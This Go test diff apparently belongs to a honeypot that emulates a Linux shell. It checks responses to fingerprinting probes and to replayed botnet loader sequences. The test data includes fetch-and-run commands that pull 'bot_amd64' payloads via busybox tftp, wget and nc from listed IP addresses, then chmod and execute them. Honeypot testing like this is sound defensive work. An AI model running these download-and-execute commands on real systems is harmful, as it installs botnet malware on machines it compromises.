@@ -374,3 +374,75 @@ func TestSessionContainerPersona(t *testing.T) {
 		t.Fatalf("namespace = %q", got)
 	}
 }
+
+func TestShellProbeSemantics(t *testing.T) {
+	p := personas[0]
+	s := NewSession("deploy", p.Hostname, p)
+	cases := []struct{ line, want string }{
+		{`sh -c 'printf "\n%s|%s\n" "math" "$((529*299+88))"'`, "\nmath|158259\n"},
+		{`sh -c 'printf "\n%s|%s\n" "pid" "$$"'`, "\npid|1402\n"},
+		{`sh -c 'set -- arg1 arg2; printf "\n%s|%s\n" "pos" "$#|$1|$2"'`, "\npos|2|arg1|arg2\n"},
+		{`sh -c 'f_test() { printf "\n%s|%s\n" "func" "$1|$#"; }; f_test value'`, "\nfunc|value|1\n"},
+		{`sh -c 'f_check_4060ed4df8cd41b377afb72b30829000() { printf '"'"'\n%s|%s\n'"'"' '"'"'check_4060ed4df8cd41b377afb72b30829000_small_function'"'"' "$1|$#"; }; f_check_4060ed4df8cd41b377afb72b30829000 '"'"'check_4060ed4df8cd41b377afb72b30829000_function_value'"'"''`, "\ncheck_4060ed4df8cd41b377afb72b30829000_small_function|check_4060ed4df8cd41b377afb72b30829000_function_value|1\n"},
+	}
+	for _, tc := range cases {
+		if got := s.Emulate(tc.line); got != tc.want {
+			t.Errorf("Emulate(%q) = %q, want %q", tc.line, got, tc.want)
+		}
+	}
+}
+
+func TestBotLoaderSimulation(t *testing.T) {
+	p := personas[0]
+	s := NewSession("root", p.Hostname, p)
+	if got := s.Emulate("cat /tmp/.botid"); !strings.Contains(got, "No such file") {
+		t.Fatalf("initial botid = %q", got)
+	}
+	if got := s.Emulate("echo QZ7X"); got != "QZ7X\n" {
+		t.Fatalf("echo = %q", got)
+	}
+	if got := s.Emulate("uname -m"); got != "x86_64\n" {
+		t.Fatalf("uname = %q", got)
+	}
+	if got := s.Emulate(`/tmp/b`); got != "" {
+		t.Fatalf("missing binary = %q", got)
+	}
+	if got := s.Emulate("cat /tmp/.botid"); !strings.Contains(got, "No such file") {
+		t.Fatalf("botid created before payload ran: %q", got)
+	}
+	if got := s.Emulate("busybox tftp -g -r bot_amd64.u -l /tmp/b.1835379.67296 196.251.102.78"); got != "" {
+		t.Fatalf("tftp = %q", got)
+	}
+	if _, ok := s.ReadFile("/tmp/b.1835379.67296"); !ok {
+		t.Fatal("tftp did not create payload file")
+	}
+	if got := s.Emulate("chmod +x /tmp/b.1835379.67296"); got != "" {
+		t.Fatalf("chmod = %q", got)
+	}
+	if got := s.Emulate("/tmp/b.1835379.67296"); got != "" {
+		t.Fatalf("payload run = %q", got)
+	}
+	if got := s.Emulate("cat /tmp/.botid"); got != simulatedBotID {
+		t.Fatalf("botid = %q", got)
+	}
+	if got := s.Emulate("cat /tmp/.botpid"); got != simulatedBotPID+"\n" {
+		t.Fatalf("botpid = %q", got)
+	}
+
+	for _, tc := range []struct {
+		name string
+		cmds []string
+	}{
+		{"wget", []string{`busybox wget -q -T 25 -O /tmp/b.2001 http://198.51.100.10:443/bot_amd64.u`, `chmod +x /tmp/b.2001`, `/tmp/b.2001`}},
+		{"nc", []string{`busybox nc 198.51.100.10 31350 > /tmp/b.2002`, `chmod +x /tmp/b.2002`, `/tmp/b.2002`}},
+		{"gunzip", []string{`busybox wget -q -T 25 -O /tmp/b.2003.gz http://198.51.100.10:443/bot_amd64.gz`, `gunzip -c /tmp/b.2003.gz > /tmp/b.2003`, `chmod +x /tmp/b.2003`, `/tmp/b.2003`}},
+	} {
+		sub := NewSession("root", p.Hostname, p)
+		for _, cmd := range tc.cmds {
+			sub.Emulate(cmd)
+		}
+		if got := sub.Emulate("cat /tmp/.botid"); got != simulatedBotID {
+			t.Errorf("%s botid = %q", tc.name, got)
+		}
+	}
+}
